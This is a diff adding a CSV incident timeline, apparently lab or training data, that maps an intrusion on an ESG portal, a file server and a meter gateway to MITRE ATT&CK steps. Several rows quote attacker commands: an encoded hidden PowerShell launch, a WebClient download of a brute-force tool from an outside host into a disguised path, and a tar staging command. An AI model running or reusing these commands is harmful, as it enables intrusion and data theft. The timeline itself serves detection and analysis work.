@@ -1,0 +1,26 @@
+start,end,events,log_source,mitre_tactic,mitre_technique,activity
+2026-11-18 10:02:12,2026-11-18 10:06:29,260,esg:web,Reconnaissance,T1595.002,Vulnerability scan of ESG portal (GET /api/v1/docs -> 200)  [260 events]
+2026-11-18 10:21:05,2026-11-18 10:29:17,142,esg:web,Credential Access,T1110.001,Failed portal login for rahul.mehta  [142 events]
+2026-11-18 10:29:41,2026-11-18 10:29:41,1,esg:web,Initial Access,T1078,Successful portal login as rahul.mehta
+2026-11-18 10:31:20,2026-11-18 10:44:55,39,esg:web,Collection,T1213,ESG document browsing / download / export through the portal as rahul.mehta  [39 events; total 209.0 MB]
+2026-11-18 10:46:10,2026-11-18 10:46:10,1,esg:firewall,Initial Access,T1133,SSL-VPN login rahul.mehta from 203.0.113.66 (NL) -> 10.10.99.23
+2026-11-18 10:47:02,2026-11-18 10:49:23,14,esg:winsec,Credential Access,T1110.001,Failed RDP logon for Administrator on FS-ESG01.sahyadri.local from 10.10.99.23 (DESKTOP-7Q3K1LM)  [14 events]
+2026-11-18 10:52:13,2026-11-18 10:52:13,1,esg:winsec,Lateral Movement,T1021.001,RDP logon rahul.mehta on FS-ESG01.sahyadri.local from 10.10.99.23
+2026-11-18 10:55:40,2026-11-18 10:55:41,2,esg:winsec,Execution,T1059.001,PowerShell: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB  [2 events]
+2026-11-18 10:55:42,2026-11-18 10:55:42,1,esg:firewall,Command and Control,T1105,Tool download from 198.51.100.23 (0.0 MB in)
+2026-11-18 10:55:52,2026-11-18 10:55:52,1,esg:winsec,Execution,T1059.001,"PowerShell: $wc=New-Object Net.WebClient; $wc.DownloadFile('http://198.51.100.23/t/sshbrute.exe','C:\Users\Public\svchost3"
+2026-11-18 10:55:53,2026-11-18 10:55:53,1,esg:firewall,Command and Control,T1105,Tool download from 198.51.100.23 (6.5 MB in)
+2026-11-18 11:03:27,2026-11-18 11:03:27,1,esg:winsec,Persistence,T1136.001,Local account svc_backup2 created by rahul.mehta
+2026-11-18 11:03:41,2026-11-18 11:03:41,1,esg:winsec,Privilege Escalation,T1098,svc_backup2 added to Administrators by rahul.mehta
+2026-11-18 11:05:02,2026-11-18 11:05:02,1,esg:winsec,Lateral Movement,T1021.001,RDP logon svc_backup2 on FS-ESG01.sahyadri.local from 10.10.99.23
+2026-11-18 11:05:02,2026-11-18 11:05:02,1,esg:winsec,Privilege Escalation,T1078.003,Admin privileges assigned to svc_backup2 logon
+2026-11-18 11:12:04,2026-11-18 11:15:32,46,esg:linux_auth,Credential Access,T1110.001,"Failed SSH login root@meter-gw01 from 10.10.10.21  [46 events; accounts: admin, meteradmin, root]"
+2026-11-18 11:15:48,2026-11-18 11:15:48,1,esg:linux_auth,Lateral Movement,T1021.004,SSH login meteradmin@meter-gw01 from 10.10.10.21 (password)
+2026-11-18 11:17:10,2026-11-18 11:17:10,1,esg:linux_auth,Privilege Escalation,T1548.003,sudo as root by meteradmin: /usr/bin/id
+2026-11-18 11:18:31,2026-11-18 11:18:31,1,esg:linux_auth,Collection,T1560.001,Archive via sudo: /bin/tar czf /tmp/.m.tgz /var/lib/meterdata /etc/meter-gw
+2026-11-18 11:19:02,2026-11-18 11:19:02,1,esg:linux_auth,Privilege Escalation,T1548.003,sudo as root by meteradmin: /bin/chmod 644 /tmp/.m.tgz
+2026-11-18 11:22:14,2026-11-18 11:22:14,1,esg:linux_auth,Lateral Movement,T1021.004,SSH login meteradmin@meter-gw01 from 10.10.10.21 (password)
+2026-11-18 11:22:14,2026-11-18 11:22:14,1,esg:firewall,Exfiltration,T1041,Staging: 486 MB pulled 10.10.10.21 <- 10.10.30.5 over SSH
+2026-11-18 11:24:05,2026-11-18 11:27:40,4,esg:firewall,Exfiltration,T1041,Upload 120 MB 10.10.10.21 -> 198.51.100.23:443  [4 events; total 480.0 MB]
+2026-11-18 11:31:09,2026-11-18 11:31:09,1,esg:winsec,Defense Evasion,T1070.001,Security log cleared by svc_backup2 on FS-ESG01.sahyadri.local
+2026-11-18 11:33:20,2026-11-18 11:33:20,1,esg:firewall,Initial Access,T1133,SSL-VPN session ended for rahul.mehta (from 203.0.113.66)
